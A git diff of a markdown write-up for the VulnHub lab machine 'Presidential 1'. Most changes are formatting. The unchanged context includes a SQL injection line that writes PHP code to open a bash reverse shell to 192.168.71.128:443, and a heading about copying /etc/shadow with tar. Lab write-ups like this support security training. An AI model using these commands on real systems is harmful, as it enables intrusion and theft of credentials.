@@ -1,6 +1,8 @@
 ---
 description: >-
-  Presidential 1 VulnHub Linux machine writeup covering Web enumeration, information leakage, Virtual Hosting, and Subdomain enumeration, with practical commands, foothold analysis, and privilege escalation notes.
+  Presidential 1 VulnHub Linux machine writeup covering Web enumeration,
+  information leakage, Virtual Hosting, and Subdomain enumeration, with
+  practical commands, foothold analysis, and privilege escala
 icon: linux
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Presidential: 1 VulnHub Writeup
+
 {% embed url="https://www.vulnhub.com/entry/presidential-1,500/" %}
 
 {% hint style="warning" %}
@@ -243,13 +247,13 @@ SELECT 'testing';
 
 <figure><img src="../../../.gitbook/assets/image (1969).png" alt=""><figcaption></figcaption></figure>
 
-**SQL Command Injection to Get a [Reverse Shell](https://www.revshells.com/):**
+**SQL Command Injection to Get a** [**Reverse Shell**](https://www.revshells.com/)**:**
 
 ```sql
 select '<?php system("bash -i >& /dev/tcp/192.168.71.128/443 0>&1"); ?>';
 ```
 
-** Access to the machine finally passed:**
+\*\* Access to the machine finally passed:\*\*
 
 <figure><img src="../../../.gitbook/assets/image (1970).png" alt=""><figcaption></figcaption></figure>
 
@@ -306,7 +310,7 @@ Use the `getcap` command to explore system capabilities. Identify an ability to 
 
 <figure><img src="../../../.gitbook/assets/image (1749).png" alt=""><figcaption></figcaption></figure>
 
-** Capture /etc/shadow file with tar**
+\*\* Capture /etc/shadow file with tar\*\*
 
 Create a folder in the /tmp directory and include the /etc/shadow file with the following command:
 
